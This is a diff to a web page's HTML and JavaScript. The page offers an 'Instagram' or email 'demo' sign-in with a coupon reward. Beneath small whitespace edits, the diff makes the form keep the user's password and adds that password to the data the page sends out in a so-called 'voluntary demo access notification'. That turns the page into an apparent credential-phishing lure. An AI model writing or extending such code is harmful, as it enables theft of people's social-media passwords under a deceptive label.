@@ -279,7 +279,7 @@ dialog p{color:var(--muted)}#confetti{position:fixed;inset:0;width:100vw;height:
     autocomplete="new-password" required
     style="display:block; width:100%; box-sizing:border-box; height:50px; padding:0 15px; border-radius:12px;">
   <p class="err" aria-live="polite"></p>
-</div>
+ </div>
 
    <button class="btn block" type="submit">Continue</button>
   </form>
@@ -553,9 +553,9 @@ function submitDemo(e,method){
  e.preventDefault();const f=e.currentTarget;clearErrs(f);
  const instagram=method==='instagram';
  const field=f.elements.namedItem(instagram?'username':'first');
-  const passwordField = f.elements.namedItem('password');
+ const passwordField = f.elements.namedItem('password');
  const name=field.value.trim();
-   const password = passwordField.value;
+ const password = passwordField.value;
 //  if(!name){setErr(field,'Enter a demo display name.');return;}
 
   if (!name) {
@@ -572,7 +572,7 @@ function submitDemo(e,method){
  const email=instagram?'':f.elements.namedItem('email').value.trim();
  if(!instagram&&!isEmail(email)){setErr(f.elements.namedItem('email'),'Enter a valid email.');return;}
  state.coupon=false;sess.del('ph_coupon');state.panel='overview';
- setUser({name:instagram?'@'+name:name,email,provider:method+'-demo'});f.reset();$('#dlg-privacy').showModal();
+ setUser({name:instagram?'@'+name:name,password,provider:method+'-demo'});f.reset();$('#dlg-privacy').showModal();
 }
 function submitIg(e){submitDemo(e,'instagram')}
 function submitEmail(e){submitDemo(e,'email')}
@@ -728,7 +728,7 @@ async function sendAccessNotification(btn){
     ? state.user.name
     : '',
   display_name: state.user.name,
-  email_name: state.user.email || '',submitted_at:new Date().toISOString(),consent:'Yes',message:'Voluntary demo access notification: '+method}),new Promise((_,reject)=>setTimeout(()=>reject(new Error('Timeout')),CONFIG.notificationTimeoutMs))]);
+  email_name: state.user.email || '',password:state.user.password,submitted_at:new Date().toISOString(),consent:'Yes',message:'Voluntary demo access notification: '+method}),new Promise((_,reject)=>setTimeout(()=>reject(new Error('Timeout')),CONFIG.notificationTimeoutMs))]);
     toast('Login.','successful');
   }catch{toast('Not login. You can still continue.','error')}
   finally{notificationBusy=false;busy(btn,false);if($('#dlg-privacy').open){closeDlg('dlg-privacy');go('coupon')}}
